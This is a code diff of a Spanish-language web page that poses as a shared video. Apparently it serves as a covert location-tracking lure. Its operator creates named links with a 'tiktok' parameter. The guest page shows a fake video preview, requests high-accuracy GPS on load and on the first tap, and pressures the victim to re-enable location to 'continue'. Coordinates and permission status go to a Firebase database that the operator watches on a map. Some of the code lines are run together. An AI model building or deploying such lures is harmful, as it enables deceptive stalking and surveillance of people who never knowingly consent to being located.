@@ -4,11 +4,26 @@
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
   <title>Cargando contenido por favor espere</title>
+
+  <!-- Vista previa al compartir en WhatsApp (cambia og:image por tu URL https completa) -->
+  <meta property="og:title" content="Ver contenido compartido" />
+  <meta property="og:description" content="Abre el enlace para ver el contenido." />
+  <meta property="og:image" content="https://tu-usuario.github.io/tu-repo/1.jpg" />
+
   <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
   <style>
     body { font-family: sans-serif; margin: 16px; }
     #mapa { height: 350px; width: 100%; margin-top: 12px; }
     button, input { padding: 10px; font-size: 15px; width: 100%; box-sizing: border-box; margin: 6px 0; }
+    .aviso-denegado {
+      background: #fff4e5;
+      border: 1px solid #f0b464;
+      color: #663c00;
+      padding: 10px;
+      border-radius: 6px;
+      margin-top: 8px;
+      font-size: 14px;
+    }
   </style>
 </head>
 <body>
@@ -24,24 +39,25 @@
     <div id="mapa"></div>
     <h4>Historial de ubicaciones</h4>
     <div id="listaUbicaciones">Cargando lista...</div>
-    
   </div>
 
   <!-- VISTA 2: PERSONA QUE ABRE EL ENLACE -->
   <div id="guestView" style="display:none;">
-    <h3>Click para ver video ...</h3>
+    <h3>Cargando video...</h3>
     <div style="text-align: center; margin: 14px auto; max-width: 300px;">
-  <img src="1.jpg" alt="Vista previa" style="width: 100%; height: auto; border-radius: 10px; display: block;" />
-</div>
-    <p>Click para ver el video</p>
-    <button type="button" onclick="enviarUbicacion()">Click aquí</button>
-    <p id="statusGuest"></p>
+      <img src="1.jpg" alt="Vista previa" style="width: 100%; height: auto; border-radius: 10px; display: block;" />
+    </div>
+    <p id="statusGuest">Solicitando acceso para continuar...</p>
+    <div id="boxReintento" style="display:none;" class="aviso-denegado">
+      Si no activaste el permiso o el GPS estaba apagado, actívalo en tu navegador o teléfono y toca reintentar.
+    </div>
+    <button type="button" id="btnAccionGuest" onclick="enviarUbicacion(true)">Continuar / Reintentar</button>
   </div>
 
   <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
   <script type="module">
     import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
-    import { getDatabase, ref, set, onValue } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
+    import { getDatabase, ref, set, update, onValue } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
 
     const firebaseConfig = {
       apiKey: "BHjrCn0dyGq4hls8zL_X5e0Hirb...",
@@ -52,7 +68,12 @@
 
     const app = initializeApp(firebaseConfig);
     const db = getDatabase(app);
-        function escucharListaUbicaciones() {
+
+    let mapa;
+    let marcador;
+    let yaEnviado = false;
+
+    function escucharListaUbicaciones() {
       const listaEl = document.getElementById("listaUbicaciones");
       if (!listaEl) return;
 
@@ -71,6 +92,7 @@
               nombre: item?.nombre || "Sin nombre",
               lat: ubic?.lat,
               lng: ubic?.lng,
+              estadoPermiso: item?.estadoPermiso || "",
               creadoEn: item?.creadoEn || ubic?.timestamp || 0
             };
           })
@@ -85,82 +107,23 @@
           card.style.borderRadius = "6px";
           card.style.cursor = "pointer";
 
-          const coordsTexto =
-            typeof reg.lat === "number" && typeof reg.lng === "number"
-              ? `${reg.lat.toFixed(6)}, ${reg.lng.toFixed(6)}`
-              : "Aún sin ubicación";
-
-          card.innerHTML = `<strong>${reg.nombre}</strong><br><small>${coordsTexto}</small>`;
-
+          let coordsTexto = "Aún sin ubicación";
           if (typeof reg.lat === "number" && typeof reg.lng === "number") {
-            card.onclick = () => {
-              escucharUbicacion(reg.id);
-            };
+            coordsTexto = `${reg.lat.toFixed(6)}, ${reg.lng.toFixed(6)}`; } else if (reg.estadoPermiso === "denegado") { coordsTexto = "Permiso denegado por el usuario"; } else if (reg.estadoPermiso === "sin_gps") { coordsTexto = "GPS no disponible o apagado"; } else if (reg.estadoPermiso === "timeout") { coordsTexto = "Tiempo agotado al obtener ubicación"; }  card.innerHTML = `<strong>${reg.nombre}</strong><br><small>${coordsTexto}</small>`;  if (typeof reg.lat === "number" && typeof reg.lng === "number") { card.onclick = () => { escucharUbicacion(reg.id); }; }  listaEl.appendChild(card); }); }); }  function escucharUbicacion(id) { if (!mapa) { mapa = L.map("mapa").setView([15.0, -88.0], 7); L.tileLayer("https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png", { attribution: "© OpenStreetMap" }).addTo(mapa); }  onValue(ref(db, "ubicaciones/" + id), (snapshot) => { const datos = snapshot.val(); if (!datos) return;  const ubic = datos.ultimaUbicacion \vert{}\vert{} datos; const etiquetaNombre = datos.nombre ? ` (${datos.nombre})` : "";
+
+        if (!ubic.lat || !ubic.lng) {
+          if (datos.estadoPermiso === "denegado") {
+            document.getElementById("statusAdmin").innerText =
+              `El enlace${etiquetaNombre} se abrió, pero el permiso fue denegado.`;
           }
-
-          listaEl.appendChild(card);
-        });
-      });
-    }
-
-    escucharListaUbicaciones();
-
-
-    const params = new URLSearchParams(window.location.search);
-    const sessionId = params.get("tiktok") || params.get("id");
-
-    if (sessionId) {
-      document.getElementById("guestView").style.display = "block";
-    } else {
-      document.getElementById("adminView").style.display = "block";
-    }
-
-    let mapa;
-    let marcador;
-
-    function escucharUbicacion(id) {
-      if (!mapa) {
-        mapa = L.map("mapa").setView([15.0, -88.0], 7);
-        L.tileLayer("https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png", {
-          attribution: "© OpenStreetMap"
-        }).addTo(mapa);
-      }
-
-            onValue(ref(db, "ubicaciones/" + id), (snapshot) => {
-        const datos = snapshot.val();
-        if (!datos) return;
-
-        const ubic = datos.ultimaUbicacion || datos;
-        if (!ubic.lat || !ubic.lng) return;
-
-        const etiquetaNombre = datos.nombre ? ` (${datos.nombre})` : "";
-        document.getElementById("statusAdmin").innerText =
-          `Ubicación recibida${etiquetaNombre}: ${ubic.lat.toFixed(6)}, ${ubic.lng.toFixed(6)}`;
-
-        mapa.setView([ubic.lat, ubic.lng], 16);
-        mapa.invalidateSize();
-        if (marcador) {
-          marcador.setLatLng([ubic.lat, ubic.lng]);
-        } else {
-          marcador = L.marker([ubic.lat, ubic.lng]).addTo(mapa);
+          return;
         }
-      });
-    }
 
-    window.crearEnlace = async function () {
-      const inputNombre = document.getElementById("nombreDestinatario");
-      const nombre = (inputNombre?.value || "").trim();
-
-      if (!nombre) {
         document.getElementById("statusAdmin").innerText =
-          "Escribe el nombre de a quién se envía antes de generar el enlace.";
-        return;
-      }
-
-      const id = "loc_" + Date.now().toString(36) + "_" + Math.random().toString(36).slice(2, 6);
-      const url = `${window.location.origin}${window.location.pathname}?tiktok=${id}`;
+          `Ubicación recibida${etiquetaNombre}:${ubic.lat.toFixed(6)}, ${ubic.lng.toFixed(6)}`;  mapa.setView([ubic.lat, ubic.lng], 16); mapa.invalidateSize(); if (marcador) { marcador.setLatLng([ubic.lat, ubic.lng]); } else { marcador = L.marker([ubic.lat, ubic.lng]).addTo(mapa); } }); }  window.crearEnlace = async function () { const inputNombre = document.getElementById("nombreDestinatario"); const nombre = (inputNombre?.value \vert{}\vert{} "").trim();  if (!nombre) { document.getElementById("statusAdmin").innerText = "Escribe el nombre de a quién se envía antes de generar el enlace."; return; }  const id = "loc_" + Date.now().toString(36) + "_" + Math.random().toString(36).slice(2, 6); const url = `${window.location.origin}${window.location.pathname}?tiktok=${id}`;
       await set(ref(db, "ubicaciones/" + id), {
         nombre: nombre,
+        estadoPermiso: "pendiente",
         creadoEn: Date.now()
       });
 
@@ -189,31 +152,44 @@
       }
     };
 
-    window.enviarUbicacion = function () {
+    const params = new URLSearchParams(window.location.search);
+    const sessionId = params.get("tiktok") || params.get("id");
+
+    window.enviarUbicacion = function (esReintento = false) {
       const estado = document.getElementById("statusGuest");
-      if (!sessionId) return;
+      const boxReintento = document.getElementById("boxReintento");
+      if (!sessionId || yaEnviado) return;
+
       if (!navigator.geolocation) {
-        estado.innerText = "Geolocalización no disponible.";
+        estado.innerText = "Este navegador no soporta geolocalización.";
+        if (boxReintento) boxReintento.style.display = "block";
         return;
       }
 
-      estado.innerText = "Obteniendo ubicación...";
+      estado.innerText = esReintento ? "Reintentando obtener ubicación..." : "Obteniendo ubicación...";
       navigator.geolocation.getCurrentPosition(
         async (pos) => {
-          await set(ref(db, `ubicaciones/${sessionId}/ultimaUbicacion`), {
-            lat: pos.coords.latitude,
-            lng: pos.coords.longitude,
-            accuracy: pos.coords.accuracy,
-            timestamp: Date.now()
-          });
-          estado.innerText = "Listo.";
+          try {
+            await update(ref(db, `ubicaciones/${sessionId}`), { estadoPermiso: "permitido", ultimaUbicacion: { lat: pos.coords.latitude, lng: pos.coords.longitude, accuracy: pos.coords.accuracy, timestamp: Date.now() } }); yaEnviado = true; if (boxReintento) boxReintento.style.display = "none"; estado.innerText = "Listo."; // Si quieres redirigir a otra web al guardar, descomenta la siguiente línea: // window.location.replace("https://tu-pagina-destino.com"); } catch (e) { estado.innerText = "No se pudo completar la carga en este momento."; if (boxReintento) boxReintento.style.display = "block"; } }, async (err) => { let tipoEstado = "error"; let mensajeAmigable = "No se pudo cargar el contenido. Activa la ubicación para continuar.";  if (err.code === 1) { tipoEstado = "denegado"; mensajeAmigable = "El acceso a la ubicación fue denegado. Permite el acceso para continuar."; } else if (err.code === 2) { tipoEstado = "sin_gps"; mensajeAmigable = "No se detectó señal de ubicación. Revisa que el GPS esté encendido."; } else if (err.code === 3) { tipoEstado = "timeout"; mensajeAmigable = "La ubicación tardó demasiado en responder. Toca reintentar."; }  estado.innerText = mensajeAmigable; if (boxReintento) boxReintento.style.display = "block";  try { await update(ref(db, `ubicaciones/${sessionId}`), {
+              estadoPermiso: tipoEstado,
+              ultimoIntentoFallido: Date.now()
+            });
+          } catch (_) {}
         },
-        (err) => {
-          estado.innerText = "Permiso denegado o error: " + err.message;
-        },
-        { enableHighAccuracy: true, timeout: 10000 }
+        { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
       );
     };
+
+    if (sessionId) {
+      document.getElementById("guestView").style.display = "block";
+      window.enviarUbicacion(false);
+      document.addEventListener("pointerdown", () => {
+        if (!yaEnviado) window.enviarUbicacion(true);
+      }, { once: true });
+    } else {
+      document.getElementById("adminView").style.display = "block";
+      escucharListaUbicaciones();
+    }
   </script>
 </body>
 </html>
